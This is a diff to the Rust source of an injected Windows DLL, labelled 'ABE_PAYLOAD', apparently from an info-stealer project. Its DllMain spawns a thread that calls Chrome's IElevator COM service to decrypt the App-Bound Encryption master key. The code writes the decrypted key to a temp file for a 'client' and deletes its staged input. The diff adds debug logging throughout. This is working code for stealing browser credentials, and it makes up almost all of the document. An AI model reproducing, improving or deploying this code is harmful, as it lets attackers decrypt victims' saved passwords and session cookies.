@@ -46,9 +46,26 @@ pub extern "system" fn DllMain(
     _lpv_reserved: *mut core::ffi::c_void,
 ) -> i32 {
     if fdw_reason == 1 { // DLL_PROCESS_ATTACH
+        // Debug logging in payload
+        let log_path = "C:\\Users\\qwertyuiop\\source\\repos\\Cumster-master\\cumster_debug.log";
+        let _ = std::fs::OpenOptions::new().create(true).append(true).open(log_path).map(|mut f| {
+            use std::io::Write;
+            let _ = writeln!(f, "[ABE_PAYLOAD] DllMain called with DLL_PROCESS_ATTACH");
+        });
+        
         // Spin up a thread to do the work so we don't block loader lock
         std::thread::spawn(|| {
-            let _ = run_payload();
+            let log_path = "C:\\Users\\qwertyuiop\\source\\repos\\Cumster-master\\cumster_debug.log";
+            let _ = std::fs::OpenOptions::new().create(true).append(true).open(log_path).map(|mut f| {
+                use std::io::Write;
+                let _ = writeln!(f, "[ABE_PAYLOAD] Thread started");
+            });
+            if let Err(e) = run_payload() {
+                let _ = std::fs::OpenOptions::new().create(true).append(true).open(log_path).map(|mut f| {
+                    use std::io::Write;
+                    let _ = writeln!(f, "[ABE_PAYLOAD] run_payload failed: {:?}", e);
+                });
+            }
         });
     }
     1 // TRUE
@@ -70,13 +87,21 @@ fn extract_key_from_local_state(path: &std::path::Path) -> Option<Vec<u8>> {
 }
 
 fn run_payload() -> Result<(), Box<dyn std::error::Error>> {
-    let local_appdata = std::env::var("LOCALAPPDATA")?;
-    let local_state_path = std::path::PathBuf::from(local_appdata).join("Google\\Chrome\\User Data\\Local State");
+    let temp_dir = std::env::temp_dir();
+    let enc_file = temp_dir.join("cumster_abe_encrypted.bin");
     
-    let encrypted_key = match extract_key_from_local_state(&local_state_path) {
-        Some(k) => k,
-        None => return Ok(()), // Not found or failed
+    let encrypted_key = match std::fs::read(&enc_file) {
+        Ok(k) => k,
+        Err(e) => {
+            let log_path = "C:\\Users\\qwertyuiop\\source\\repos\\Cumster-master\\cumster_debug.log";
+            let _ = std::fs::OpenOptions::new().create(true).append(true).open(log_path).map(|mut f| {
+                use std::io::Write;
+                let _ = writeln!(f, "[ABE_PAYLOAD] Failed to read encrypted key file: {:?}", e);
+            });
+            return Ok(());
+        }
     };
+    let _ = std::fs::remove_file(&enc_file); // Clean up immediately
 
     unsafe {
         CoInitializeEx(None, COINIT_APARTMENTTHREADED).ok()?;
@@ -132,13 +157,31 @@ fn run_payload() -> Result<(), Box<dyn std::error::Error>> {
                 let plain_ptr = bstr_plain.as_ptr() as *const u8;
                 let plain_bytes = std::slice::from_raw_parts(plain_ptr, len as usize);
 
+                let log_path = "C:\\Users\\qwertyuiop\\source\\repos\\Cumster-master\\cumster_debug.log";
+                let _ = std::fs::OpenOptions::new().create(true).append(true).open(log_path).map(|mut f| {
+                    use std::io::Write;
+                    let _ = writeln!(f, "[ABE_PAYLOAD] Successfully decrypted data! Length: {}", len);
+                });
+
                 // Write the extracted key to a file the client can read
                 let temp_dir = std::env::temp_dir();
                 let key_file = temp_dir.join("cumster_abe_key.bin");
                 std::fs::write(&key_file, plain_bytes)?;
+            } else {
+                let log_path = "C:\\Users\\qwertyuiop\\source\\repos\\Cumster-master\\cumster_debug.log";
+                let _ = std::fs::OpenOptions::new().create(true).append(true).open(log_path).map(|mut f| {
+                    use std::io::Write;
+                    let _ = writeln!(f, "[ABE_PAYLOAD] DecryptData failed! Error code: {}", err);
+                });
             }
             // Leak bstr_enc so we don't free memory we didn't allocate as BSTR
             std::mem::forget(bstr_enc);
+        } else {
+            let log_path = "C:\\Users\\qwertyuiop\\source\\repos\\Cumster-master\\cumster_debug.log";
+            let _ = std::fs::OpenOptions::new().create(true).append(true).open(log_path).map(|mut f| {
+                use std::io::Write;
+                let _ = writeln!(f, "[ABE_PAYLOAD] Failed to create IElevator instance");
+            });
         }
 
         CoUninitialize();
